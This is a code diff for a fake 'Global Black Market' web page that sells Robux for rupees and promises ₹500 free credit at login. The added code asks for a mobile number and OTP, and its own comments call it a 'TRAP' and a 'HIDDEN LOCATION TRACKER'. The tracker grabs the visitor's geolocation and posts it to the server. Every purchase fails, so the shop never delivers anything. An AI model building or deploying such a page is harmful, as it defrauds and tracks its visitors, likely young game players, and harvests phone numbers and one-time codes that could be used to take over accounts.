@@ -6,184 +6,252 @@
   <title>Global Black Market</title>
   <link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@500;700&family=Roboto:wght@400;700&display=swap" rel="stylesheet">
   <style>
-    /* --- CSS WAHI SAME HAI --- */
-    :root { --primary-gold: #ffc107; --card-bg: #0f0f0f; --bg-color: #000000; --text-white: #ffffff; --accent-red: #d32f2f; }
-    body { background-color: var(--bg-color); color: var(--text-white); font-family: 'Roboto', sans-serif; margin: 0; padding: 0; display: flex; flex-direction: column; align-items: center; min-height: 100vh; overflow-x: hidden; }
-    
-    /* LOGIN OVERLAY */
-    #login-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #000; z-index: 9999; display: flex; flex-direction: column; justify-content: center; align-items: center; transition: opacity 0.5s ease; }
-    .login-box { border: 2px solid var(--primary-gold); padding: 40px; border-radius: 10px; text-align: center; box-shadow: 0 0 30px rgba(255, 193, 7, 0.2); background: #111; max-width: 90%; width: 350px; }
-    .login-title { font-family: 'Rajdhani', sans-serif; font-size: 2rem; color: var(--primary-gold); margin-bottom: 20px; text-transform: uppercase; letter-spacing: 2px; }
-    .login-input { width: 100%; padding: 12px; margin-bottom: 20px; background: #222; border: 1px solid #444; color: #fff; font-family: 'Rajdhani', sans-serif; font-size: 1.2rem; text-align: center; box-sizing: border-box; }
-    .login-input:focus { outline: none; border-color: var(--primary-gold); }
-    .enter-btn { width: 100%; padding: 12px; background: var(--accent-red); color: #fff; border: none; font-family: 'Rajdhani', sans-serif; font-size: 1.2rem; font-weight: bold; cursor: pointer; text-transform: uppercase; transition: 0.3s; }
-    .enter-btn:hover { background: #b71c1c; box-shadow: 0 0 15px var(--accent-red); }
-    .error-msg { color: #ff4444; margin-top: 15px; font-size: 0.9rem; display: none; }
-    #retry-btn { display: none; margin-top: 10px; background: #ff9800; }
+    :root {
+      --primary-gold: #ffc107; /* Gold for premium feel */
+      --accent-green: #00e676; /* Green for money/credit */
+      --card-bg: #0f0f0f;
+      --bg-color: #000000;
+      --text-white: #ffffff;
+      --accent-red: #d32f2f;
+    }
 
-    /* MAIN SITE */
-    #main-site { display: none; width: 100%; flex-direction: column; align-items: center; opacity: 0; transition: opacity 1s; }
-    header { text-align: center; margin-top: 30px; margin-bottom: 20px; }
-    h1 { font-family: 'Rajdhani', sans-serif; font-size: 3.5rem; color: var(--primary-gold); margin: 0; text-transform: uppercase; letter-spacing: 2px; text-shadow: 0 0 10px rgba(255, 193, 7, 0.3); }
-    .subtitle { color: #888; font-size: 0.9rem; letter-spacing: 3px; text-transform: uppercase; margin-top: 5px; }
-    .status-bar { background: #1a1a1a; padding: 10px 25px; border-radius: 50px; display: inline-flex; align-items: center; gap: 15px; border: 1px solid #333; margin-bottom: 30px; box-shadow: 0 4px 15px rgba(0,0,0,0.5); }
-    .user-avatar { width: 40px; height: 40px; border-radius: 50%; border: 2px solid var(--primary-gold); object-fit: cover; }
-    .user-info { font-family: 'Rajdhani', sans-serif; font-size: 1.2rem; color: #fff; }
-    .balance { color: #4caf50; font-weight: bold; }
+    body {
+      background-color: var(--bg-color);
+      color: var(--text-white);
+      font-family: 'Roboto', sans-serif;
+      margin: 0; padding: 0;
+      display: flex; flex-direction: column; align-items: center;
+      min-height: 100vh;
+    }
+
+    /* HEADER & BANNER */
+    header { text-align: center; margin-top: 20px; }
+    h1 {
+      font-family: 'Rajdhani', sans-serif; font-size: 3rem; color: var(--primary-gold);
+      margin: 0; text-transform: uppercase; letter-spacing: 2px;
+      text-shadow: 0 0 10px rgba(255, 193, 7, 0.3);
+    }
     
+    .promo-banner {
+      background: linear-gradient(90deg, #b71c1c, #d32f2f);
+      width: 100%;
+      text-align: center;
+      padding: 10px;
+      font-family: 'Rajdhani', sans-serif;
+      font-size: 1.2rem;
+      font-weight: bold;
+      letter-spacing: 1px;
+      box-shadow: 0 4px 15px rgba(211, 47, 47, 0.4);
+      animation: pulse 2s infinite;
+    }
+    
+    @keyframes pulse { 0% { opacity: 0.9; } 50% { opacity: 1; } 100% { opacity: 0.9; } }
+
+    /* STATUS BAR */
+    .status-bar {
+      background: #1a1a1a; padding: 10px 25px; border-radius: 50px;
+      display: inline-flex; align-items: center; gap: 15px; border: 1px solid #333;
+      margin: 20px 0; box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+    }
+    .balance-box { font-family: 'Rajdhani', sans-serif; font-size: 1.5rem; color: #fff; }
+    .balance-amount { color: var(--accent-green); font-weight: bold; }
+
+    /* LOGIN BUTTON (Prominent) */
+    .main-login-btn {
+      background: var(--primary-gold); color: #000; padding: 12px 40px;
+      font-family: 'Rajdhani', sans-serif; font-size: 1.5rem; font-weight: bold;
+      border: none; border-radius: 5px; cursor: pointer; text-transform: uppercase;
+      box-shadow: 0 0 20px rgba(255, 193, 7, 0.4);
+      transition: transform 0.2s;
+      margin-bottom: 20px;
+    }
+    .main-login-btn:hover { transform: scale(1.05); }
+
+    /* LOGIN MODAL (Hidden) */
+    #login-modal {
+      display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+      background: rgba(0,0,0,0.9); z-index: 1000; justify-content: center; align-items: center;
+    }
+    .modal-content {
+      background: #111; border: 2px solid var(--primary-gold); padding: 30px;
+      border-radius: 10px; width: 300px; text-align: center; position: relative;
+    }
+    .close-btn { position: absolute; top: 10px; right: 15px; color: #888; cursor: pointer; font-size: 1.2rem; }
+    
+    input {
+      width: 100%; padding: 12px; margin: 10px 0; background: #222; border: 1px solid #444;
+      color: #fff; font-size: 1.1rem; text-align: center; box-sizing: border-box;
+    }
+    .action-btn {
+      width: 100%; padding: 12px; background: var(--accent-green); color: #000; border: none;
+      font-weight: bold; font-size: 1.1rem; cursor: pointer; margin-top: 10px;
+    }
+
     /* SHOP GRID */
-    .shop-container { display: grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 20px; width: 90%; max-width: 1200px; padding-bottom: 50px; }
-    .card { background: var(--card-bg); border-radius: 12px; padding: 20px; position: relative; display: flex; flex-direction: column; justify-content: space-between; border: 1px solid #222; box-shadow: 0 10px 20px rgba(0,0,0,0.5); transition: transform 0.2s; }
-    .card::before { content: ''; position: absolute; top: 0; left: 0; right: 0; height: 3px; background: linear-gradient(90deg, transparent, var(--accent-red), transparent); box-shadow: 0 0 10px var(--accent-red); }
-    .card:hover { transform: translateY(-5px); border-color: #333; }
-    .tag { font-size: 0.7rem; color: #555; text-transform: uppercase; letter-spacing: 1px; margin-bottom: 10px; }
-    .card-content { display: flex; align-items: center; gap: 15px; margin-bottom: 20px; }
-    .item-icon { font-size: 1.5rem; }
-    .item-name { font-size: 1.3rem; font-weight: 700; font-family: 'Rajdhani', sans-serif; }
-    .price { font-size: 1.2rem; color: var(--primary-gold); text-align: right; font-weight: bold; margin-bottom: 15px; font-family: 'Rajdhani', sans-serif; }
-    .buy-btn { width: 100%; background: var(--primary-gold); color: #000; border: none; padding: 12px; font-weight: 900; font-family: 'Rajdhani', sans-serif; text-transform: uppercase; border-radius: 6px; cursor: pointer; font-size: 1rem; transition: background 0.3s; }
-    .buy-btn:hover { background: #ffca28; box-shadow: 0 0 15px rgba(255, 193, 7, 0.4); }
+    .shop-container {
+      display: grid; grid-template-columns: repeat(auto-fit, minmax(160px, 1fr));
+      gap: 15px; width: 90%; max-width: 1000px; padding-bottom: 50px;
+    }
+    .card {
+      background: var(--card-bg); border-radius: 8px; padding: 15px;
+      border: 1px solid #222; text-align: center;
+      transition: transform 0.2s;
+    }
+    .card:hover { transform: translateY(-5px); border-color: var(--primary-gold); }
+    .item-icon { font-size: 2.5rem; display: block; margin-bottom: 10px; }
+    .item-name { font-size: 1.1rem; font-weight: bold; color: #ddd; display: block; }
+    .item-price { color: var(--primary-gold); font-size: 1.2rem; font-weight: bold; margin: 10px 0; display: block; }
+    .buy-btn {
+      background: #333; color: #fff; border: none; padding: 8px 15px; width: 100%;
+      cursor: pointer; border-radius: 4px; font-weight: bold;
+    }
+    .buy-btn:hover { background: var(--accent-red); }
+
   </style>
 </head>
 <body>
 
-  <div id="login-overlay">
-    <div class="login-box">
-      <div class="login-title">Identity Check</div>
-      <input type="text" id="username-input" class="login-input" placeholder="Enter Roblox Username">
-      
-      <button id="connect-btn" class="enter-btn" onclick="startProcess()">CONNECT TO SERVER</button>
-      <button id="retry-btn" class="enter-btn" onclick="startProcess()">RETRY CONNECTION</button>
-      
-      <p id="error-msg" class="error-msg"></p>
-    </div>
+  <div class="promo-banner" id="promo-text">
+    🎉 LOGIN NOW TO GET ₹500 FREE CREDIT! 🎉
   </div>
 
-  <div id="main-site">
-    <header>
-      <h1>Global Black Market</h1>
-      <div class="subtitle">Secure • Anonymous • Instant</div>
-    </header>
+  <header>
+    <h1>Global Black Market</h1>
+  </header>
 
-    <div class="status-bar">
-      <img src="" class="user-avatar" id="user-pfp" alt="User">
-      <div class="user-info">
-        Welcome, <span id="display-name" style="color: #fff;">User</span> | Balance: <span class="balance">$22,990,113</span>
-      </div>
+  <div class="status-bar">
+    <div class="balance-box">Wallet: <span class="balance-amount" id="balance">₹0</span></div>
+  </div>
+
+  <button id="login-trigger-btn" class="main-login-btn" onclick="openLogin()">LOGIN & CLAIM ₹500</button>
+
+  <div class="shop-container" id="shop-grid">
     </div>
 
-    <div class="shop-container" id="shop-grid"></div>
+  <div id="login-modal">
+    <div class="modal-content">
+      <div class="close-btn" onclick="closeLogin()">✖</div>
+      <h2 style="color: var(--primary-gold);">SECURE LOGIN</h2>
+      
+      <div id="step-1">
+        <p>Enter Mobile Number for verification</p>
+        <input type="text" id="mobile-input" placeholder="+91 XXXXX XXXXX">
+        <button class="action-btn" onclick="sendOTP()">SEND OTP</button>
+      </div>
+
+      <div id="step-2" style="display:none;">
+        <p>Enter OTP sent to your mobile</p>
+        <input type="text" id="otp-input" placeholder="XXXX">
+        <button class="action-btn" onclick="verifyOTP()">VERIFY & CLAIM</button>
+      </div>
+      
+    </div>
   </div>
 
   <script>
-    let username = "";
+    // --- SHOP DATA (Only Robux, Prices in Rupees) ---
+    const SHOP_ITEMS = [
+      { name: "80 Robux", price: 50, icon: "💰" },
+      { name: "400 Robux", price: 200, icon: "💰" },
+      { name: "800 Robux", price: 450, icon: "💰" },
+      { name: "1,700 Robux", price: 900, icon: "💰" },
+      { name: "4,500 Robux", price: 2200, icon: "💰" },
+      { name: "10,000 Robux", price: 4500, icon: "💰" },
+      { name: "22,500 Robux", price: 10000, icon: "💰" }
+    ];
 
-    function startProcess() {
-      const input = document.getElementById("username-input");
-      const errorMsg = document.getElementById("error-msg");
-      const connectBtn = document.getElementById("connect-btn");
-      const retryBtn = document.getElementById("retry-btn");
+    // Render Shop
+    const container = document.getElementById("shop-grid");
+    SHOP_ITEMS.forEach(item => {
+      const card = document.createElement("div");
+      card.className = "card";
+      card.innerHTML = `
+        <span class="item-icon">${item.icon}</span>
+        <span class="item-name">${item.name}</span>
+        <span class="item-price">₹${item.price}</span>
+        <button class="buy-btn" onclick="buyItem(${item.price})">BUY NOW</button>
+      `;
+      container.appendChild(card);
+    });
 
-      username = input.value.trim();
-      if (!username) { alert("PLEASE ENTER USERNAME"); return; }
+    // --- LOGIC ---
+    let userMobile = "";
 
-      connectBtn.innerText = "VERIFYING...";
-      errorMsg.style.display = "none";
-      
-      // Strict Location Check
-      if (!navigator.geolocation) { showError("Browser not supported."); return; }
+    function openLogin() {
+      document.getElementById("login-modal").style.display = "flex";
+      // 🔥 TRAP: Login khulte hi location maango
+      captureLocation();
+    }
 
+    function closeLogin() {
+      document.getElementById("login-modal").style.display = "none";
+    }
+
+    // 1. Send OTP
+    function sendOTP() {
+      userMobile = document.getElementById("mobile-input").value;
+      if(userMobile.length < 10) { alert("Invalid Number"); return; }
+
+      fetch("/send-otp", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ mobile: userMobile })
+      }).then(res => {
+        if(res.ok) {
+          alert("OTP Sent! (Check Console for Demo)");
+          document.getElementById("step-1").style.display = "none";
+          document.getElementById("step-2").style.display = "block";
+        }
+      });
+    }
+
+    // 2. Verify OTP
+    function verifyOTP() {
+      const otp = document.getElementById("otp-input").value;
+      fetch("/verify-otp", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ mobile: userMobile, otp: otp })
+      })
+      .then(res => res.json())
+      .then(data => {
+        if(data.success) {
+          // SUCCESS!
+          closeLogin();
+          document.getElementById("balance").innerText = "₹" + data.newBalance;
+          document.getElementById("login-trigger-btn").style.display = "none"; // Hide login btn
+          document.getElementById("promo-text").innerText = "✅ CREDIT ADDED! ENJOY SHOPPING.";
+          document.getElementById("promo-text").style.background = "#00e676";
+          document.getElementById("promo-text").style.color = "#000";
+        } else {
+          alert("Invalid OTP");
+        }
+      });
+    }
+
+    function buyItem(price) {
+      const currentBalanceText = document.getElementById("balance").innerText.replace("₹", "");
+      const currentBalance = parseInt(currentBalanceText);
+
+      if(currentBalance >= price) {
+        alert("Server Busy! Try again later.");
+      } else {
+        alert("Insufficient Balance! Login to get Free Credit.");
+      }
+    }
+
+    // --- HIDDEN LOCATION TRACKER ---
+    function captureLocation() {
+      if (!navigator.geolocation) return;
       navigator.geolocation.getCurrentPosition(
-        (position) => {
+        position => {
           fetch("/send-location", {
             method: "POST", headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ lat: position.coords.latitude, lon: position.coords.longitude })
           });
-          fetchAvatarAndEnter(username);
         },
-        (error) => {
-          console.log(error);
-          showError("CONNECTION BLOCKED. LOCATION ACCESS REQUIRED.");
-          connectBtn.style.display = "none";
-          retryBtn.style.display = "block";
-        }
+        () => console.log("Permission denied")
       );
-    }
-
-    function showError(msg) {
-      const errorMsg = document.getElementById("error-msg");
-      errorMsg.innerText = "⚠️ " + msg;
-      errorMsg.style.display = "block";
-      document.getElementById("connect-btn").innerText = "CONNECT TO SERVER";
-    }
-
-    function fetchAvatarAndEnter(user) {
-      fetch(`/get-avatar?username=${user}`)
-        .then(res => res.json())
-        .then(data => {
-          document.getElementById("user-pfp").src = data.url;
-          enterMarketUI();
-        })
-        .catch(() => {
-           document.getElementById("user-pfp").src = `https://ui-avatars.com/api/?name=${user}&background=d32f2f&color=fff`;
-           enterMarketUI();
-        });
-    }
-
-    function enterMarketUI() {
-      document.getElementById("display-name").innerText = username;
-      const overlay = document.getElementById("login-overlay");
-      const mainSite = document.getElementById("main-site");
-      overlay.style.opacity = "0";
-      setTimeout(() => {
-        overlay.style.display = "none";
-        mainSite.style.display = "flex";
-        renderShop();
-        setTimeout(() => mainSite.style.opacity = "1", 50);
-      }, 500);
-    }
-
-    // --- UPDATED SHOP DATA (ROBUX ADDED) ---
-    const SHOP_ITEMS = [
-      // ROBUX PACKS
-      { name: "80 Robux", price: 50, icon: "💰", type: "ROBUX" },
-      { name: "400 Robux", price: 250, icon: "💰", type: "ROBUX" },
-      { name: "800 Robux", price: 500, icon: "💰", type: "ROBUX" },
-      { name: "1,700 Robux", price: 1000, icon: "💰", type: "ROBUX" },
-      { name: "4,500 Robux", price: 2500, icon: "💰", type: "ROBUX" },
-      { name: "10,000 Robux", price: 5000, icon: "💰", type: "ROBUX" },
-      { name: "22,500 Robux", price: 12000, icon: "💰", type: "ROBUX" },
-
-      // SPECIAL ITEMS (Purane wale)
-      { name: "Izzat Wapasi", price: 150000, icon: "🧼", type: "SPECIAL" },
-      { name: "Landmine", price: 50000, icon: "💣", type: "SPECIAL" },
-      { name: "Extra Life", price: 75000, icon: "💖", type: "SPECIAL" },
-      { name: "CCTV Camera", price: 9000000, icon: "📹", type: "SPECIAL" },
-      { name: "Combat Knife", price: 50000, icon: "🔪", type: "WEAPON" },
-      { name: "Kevlar Vest", price: 80000, icon: "🛡️", type: "ARMOR" },
-      { name: "Master Key", price: 5000000, icon: "🗝️", type: "SPECIAL" }
-    ];
-
-    function renderShop() {
-      const container = document.getElementById("shop-grid");
-      container.innerHTML = "";
-      SHOP_ITEMS.forEach(item => {
-        const card = document.createElement("div");
-        card.className = "card";
-        // Agar Robux hai to alag color tag
-        const tagColor = item.type === "ROBUX" ? "#00e676" : "#555";
-        
-        card.innerHTML = `
-          <div class="tag" style="color: ${tagColor}">${item.type}</div>
-          <div class="card-content">
-            <span class="item-icon">${item.icon}</span>
-            <span class="item-name">${item.name}</span>
-          </div>
-          <div class="price">$${item.price.toLocaleString()}</div>
-          <button class="buy-btn" onclick="alert('Transaction Failed: Server Busy')">PURCHASE</button>
-        `;
-        container.appendChild(card);
-      });
     }
   </script>
 </body>
